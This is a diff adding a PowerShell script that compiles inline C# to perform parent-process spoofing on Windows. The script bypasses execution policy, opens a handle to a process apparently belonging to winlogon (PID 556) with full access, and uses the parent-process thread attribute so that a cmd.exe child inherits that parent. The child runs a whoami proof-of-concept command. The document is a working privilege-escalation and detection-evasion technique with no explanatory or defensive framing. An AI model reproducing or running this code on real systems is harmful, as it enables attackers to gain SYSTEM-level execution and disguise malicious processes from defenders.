@@ -1,0 +1,65 @@
+powershell -ep bypass
+
+Get-Process winlogon
+
+$code = @'
+using System;
+using System.Runtime.InteropServices;
+
+public class PPS {
+    [DllImport("kernel32.dll")]
+    static extern IntPtr OpenProcess(uint access, bool inherit, int pid);
+
+    [DllImport("kernel32.dll")]
+    static extern bool InitializeProcThreadAttributeList(IntPtr lpAttrList, int count, int flags, ref IntPtr size);
+
+    [DllImport("kernel32.dll")]
+    static extern bool UpdateProcThreadAttribute(IntPtr lpAttrList, uint flags, IntPtr attr, ref IntPtr val, IntPtr cbSize, IntPtr prev, IntPtr retSize);
+
+    [DllImport("kernel32.dll", CharSet=CharSet.Unicode)]
+    static extern bool CreateProcessW(string app, string cmd, IntPtr pa, IntPtr ta, bool inherit, uint flags, IntPtr env, string dir, ref STARTUPINFOEX si, out PROCESS_INFORMATION pi);
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct STARTUPINFO {
+        public int cb;
+        public IntPtr lpReserved, lpDesktop, lpTitle;
+        public int dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags;
+        public short wShowWindow, cbReserved2;
+        public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct STARTUPINFOEX {
+        public STARTUPINFO StartupInfo;
+        public IntPtr lpAttributeList;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_INFORMATION {
+        public IntPtr hProcess, hThread;
+        public int pid, tid;
+    }
+
+    public static void Run(int parentPid, string cmd) {
+        IntPtr hParent = OpenProcess(0x1F0FFF, false, parentPid);
+
+        IntPtr size = IntPtr.Zero;
+        InitializeProcThreadAttributeList(IntPtr.Zero, 1, 0, ref size);
+        IntPtr attrList = Marshal.AllocHGlobal(size);
+        InitializeProcThreadAttributeList(attrList, 1, 0, ref size);
+
+        IntPtr parentHandle = hParent;
+        UpdateProcThreadAttribute(attrList, 0, (IntPtr)0x00020000, ref parentHandle, (IntPtr)IntPtr.Size, IntPtr.Zero, IntPtr.Zero);
+
+        STARTUPINFOEX si = new STARTUPINFOEX();
+        si.StartupInfo.cb = Marshal.SizeOf(si);
+        si.lpAttributeList = attrList;
+
+        PROCESS_INFORMATION pi;
+        CreateProcessW(null, cmd, IntPtr.Zero, IntPtr.Zero, false, 0x00080010, IntPtr.Zero, "C:\\", ref si, out pi);
+    }
+}
+'@
+Add-Type $code
+
+[PPS]::Run(556,"cmd.exe /c whoami > C:\Users\Public\test.txt")
